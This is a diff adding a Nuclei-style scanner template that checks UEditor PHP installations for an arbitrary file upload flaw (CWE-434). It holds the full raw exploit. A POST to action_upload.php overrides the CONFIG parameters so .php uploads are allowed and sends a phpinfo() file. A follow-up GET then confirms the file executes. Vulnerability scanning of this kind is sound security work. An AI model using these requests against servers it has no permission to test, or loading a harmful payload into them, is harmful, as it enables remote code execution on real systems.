@@ -1,0 +1,71 @@
+id: ueditor-arbitrary-file-upload
+name: UEditor - PHP Arbitrary File Upload
+author: ChiragArtani
+severity: medium
+description: Detects arbitrary file upload vulnerability in UEditor PHP  by attempting to upload and execute a PHP file. This vulnerability allows remote attackers to upload arbitrary files including PHP files, potentially leading to remote code execution.
+tags:
+- ueditor
+- file-upload
+- rce
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.rescuetime.com/focus/url/https%3A%2F%2Fwww.cnblogs.com%2Fzhibing%2Fp%2F16893839.html%23_4
+info:
+  cwe-id: CWE-434
+  cvss-score: 6.1
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+variables:
+  filename: 5d6X1
+requests:
+- raw:
+  - 'POST /php/action_upload.php?action=uploadimage&CONFIG[imagePathFormat]=ueditor/php/upload/5d6X1&CONFIG[imageMaxSize]=9999999&CONFIG[imageAllowFiles][]=.php&CONFIG[imageFieldName]=5d6X1 HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryDMmqvK6b3ncX4xxA
+
+
+    ------WebKitFormBoundaryDMmqvK6b3ncX4xxA
+
+    Content-Disposition: form-data; name="5d6X1"; filename="5d6X1.php"
+
+    Content-Type: application/octet-stream
+
+
+    <?php
+
+    phpinfo();
+
+    ?>
+
+    ------WebKitFormBoundaryDMmqvK6b3ncX4xxA--'
+  - 'GET /php/upload/5d6X1.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_2, "PHP Extension")
+    - contains(body_2, "PHP Version")
+  - type: status
+    status:
+    - 200
+  extractors:
+  - type: regex
+    name: vuln_path
+    group: 0
+    regex:
+    - (?-ms:/ueditor/php/upload/5d6X1\.php)
+  - type: regex
+    group: 1
+    regex:
+    - (?-ms:>PHP Version <\/td><td class="v">([0-9.]+))
